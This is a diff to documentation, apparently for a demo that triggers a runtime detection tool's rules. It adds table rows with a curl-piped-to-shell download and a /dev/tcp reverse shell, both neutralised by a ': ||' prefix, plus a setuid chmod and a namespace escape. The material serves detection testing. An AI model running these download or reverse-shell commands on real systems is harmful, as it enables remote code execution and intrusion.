@@ -23,9 +23,14 @@ If Docker needs root, the script falls back to `sudo -n`.
 | 4 | Tooling | `apk --version` | `package-manager-in-container` |
 | 5 | Tampering | `cp /etc/hostname /etc/storefront/implant` | `write-below-etc` |
 | 6 | Cryptomining | `curl http://NODE:3333/` | `crypto-mining-port` |
-| 7 | Escape attempt | `nsenter -t 1 -m true` | `namespace-escape-tool` |
+| 7 | Payload download | `sh -c ': \|\| curl -s http://192.0.2.1/install.sh \| sh'` | `download-pipe-to-shell` |
+| 8 | Command and control | `sh -c ': \|\| bash -i >& /dev/tcp/192.0.2.1/9001 0>&1'` | `reverse-shell` |
+| 9 | Persistence | `chmod u+s /etc/storefront/implant` | `chmod-setuid` |
+| 10 | Escape attempt | `nsenter -t 1 -m true` | `namespace-escape-tool` |
 
-Every action is harmless. The pod runs as an unprivileged user with all capabilities dropped. The token output is discarded, `/etc/storefront` is an empty scratch volume, the "mining pool" is the kind node itself, and `nsenter` is refused by the kernel. kernelwatch detects the attempt in each case.
+Every action is harmless. The pod runs as an unprivileged user with all capabilities dropped. The token output is discarded, `/etc/storefront` is an empty scratch volume, the "mining pool" is the kind node itself, and `nsenter` is refused by the kernel. The `: ||` prefix keeps the download and reverse shell commands from running, and the setuid bit lands on a copy of `/etc/hostname` in a pod where privilege escalation is off. kernelwatch detects the attempt in each case.
+
+The demo image has no tool that can call `memfd_create` or `ptrace`, so those probes are exercised by the kernel tests instead.
 
 The script prints a summary and exits non-zero if any expected alert is missing.
 
